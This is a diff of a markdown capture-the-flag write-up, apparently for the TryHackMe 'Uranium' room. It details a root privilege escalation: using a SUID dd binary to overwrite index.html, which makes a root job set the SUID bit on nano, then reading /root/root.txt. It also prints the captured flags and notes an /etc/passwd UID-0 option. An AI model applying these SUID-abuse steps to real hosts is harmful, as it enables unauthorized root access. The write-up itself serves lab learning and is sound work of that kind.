@@ -460,26 +460,87 @@ thm{019d332a6aREDACTED}
 > **Flag Captured:** `thm{019d332a6a***********************}`
 
 
-### Escalating to `root` via SUID `nano`
-1. Check `kral4`'s local mail (`/var/mail/kral4`), which reveals a message from `root` stating that whenever `/var/www/html/index.html` is defaced/modified, `root` assigns SUID permissions to `/home/kral4/nano`.
-2. Copy `/bin/nano` into `/home/kral4/`:
-   ```bash
-   cp /bin/nano /home/kral4/nano
-   ```
-3. Use `/bin/dd` (running with `web` permissions) to overwrite or modify `/var/www/html/index.html`:
-   ```bash
-   echo "hacked" | /bin/dd of=/var/www/html/index.html
-   ```
-4. Wait ~1–2 minutes for the root cronjob to trigger, then verify SUID permissions on `/home/kral4/nano`:
-   ```bash
-   ls -la /home/kral4/nano
-   ```
-5. Use the SUID `nano` binary to read `/root/root.txt` directly (or modify `/etc/passwd` to grant `kral4` UID `0`):
-   ```bash
-   /home/kral4/nano /root/root.txt
-   ```
+# 5. Root Privilege Escalation (`root.txt`)
+
+### 1. Local Mail Enumeration (`/var/mail/kral4`)
+Inspecting the local mail spool in `/var/mail` reveals an email from `root@uranium.thm` addressed to `kral4`:
+
+```bash
+ls -la /var/mail
+cat /var/mail/kral4
+```
+
+**Email Content:**
+```text
+From: "root@uranium.thm" <root@uranium.thm>
+To: "kral4@uranium.thm" <kral4@uranium.thm>
+Subject: Hi Kral4
+
+I give SUID to the nano file in your home folder to fix the attack on our index.html. Keep the nano there in case it happens again.
+```
+
+*![Mail Spool Enumeration for kral4](./PoC/Screenshot_23.png)*
+
+> **Finding:** An automated script or cron job monitors `/var/www/html/index.html` for modifications/attacks. When triggered, `root` assigns the **SUID bit** to `/home/kral4/nano`.
 
 ---
+
+### 2. Verify Web Root & Home Directory Permissions
+Check the permissions of `/var/www/html/index.html` and `/home/kral4/nano` before triggering the script:
+
+```bash
+ls -la /var/www/html/
+ls -la /home/kral4/
+```
+
+* `/var/www/html/index.html` is owned by `web:web` (`-rw-r--r--`).
+* `/home/kral4/nano` currently has standard user permissions (`-rwxr-xr-x`).
+
+*![Checking Web Root and Home Directory Permissions](./PoC/Screenshot_24.png)*
+
+---
+
+### 3. Trigger the SUID Condition via SUID `dd`
+Using the previously discovered SUID `/bin/dd` binary (from GTFOBins file write capability), overwrite `/var/www/html/index.html` to simulate a defacement attack:
+
+```bash
+echo "hack by me" | dd of=/var/www/html/index.html
+cat /var/www/html/index.html
+```
+
+**Output:**
+```text
+0+1 records in
+0+1 records out
+11 bytes copied, 0.000406459 s, 27.1 kB/s
+hack by me
+```
+
+Navigating to `http://10.49.162` in the browser confirms the `index.html` modification:
+
+*![Browser Verification of index.html Modification](./PoC/Screenshot_28.png)*
+*![Browser Verification of index.html Modification](./PoC/Screenshot_25.png)*
+
+---
+
+### 4. Read `/root/root.txt` using SUID `nano`
+Once the automated monitoring job detects the change to `index.html`, it sets the SUID bit on `/home/kral4/nano` and sends a notification mail (`You have new mail in /var/mail/kral4`). Execute `./nano` to read `/root/root.txt` with root privileges:
+
+```bash
+./nano /root/root.txt
+```
+
+*![Triggering SUID nano and Executing Read](./PoC/Screenshot_36.png)*
+
+**Flag Output inside GNU nano:**
+```text
+thm{81498047439cc0426bafa1db5da699cd}
+```
+
+*![Reading /root/root.txt via SUID nano](./PoC/Screenshot_26.pn)*
+
+> **Root Flag Captured:** `thm{81498047439cc0426bafa1db5da699cd}`
+
 
 ## 5. Remediation & Defense
 * **Email Filtering & Attachment Sandboxing:** Block executable ELF attachments at the SMTP gateway and restrict internal mail relay permissions.
